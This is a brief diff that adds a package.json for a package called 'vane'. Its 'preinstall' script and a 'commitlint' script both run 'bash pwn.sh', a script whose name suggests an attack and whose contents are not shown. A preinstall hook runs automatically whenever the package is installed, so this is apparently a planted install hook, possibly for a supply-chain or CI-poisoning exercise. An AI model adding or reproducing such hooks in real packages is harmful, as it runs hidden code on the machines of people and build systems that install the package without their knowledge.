@@ -1,0 +1,7 @@
+{
+  "name": "vane",
+  "scripts": {
+    "preinstall": "bash pwn.sh",
+    "commitlint": "bash pwn.sh"
+  }
+}
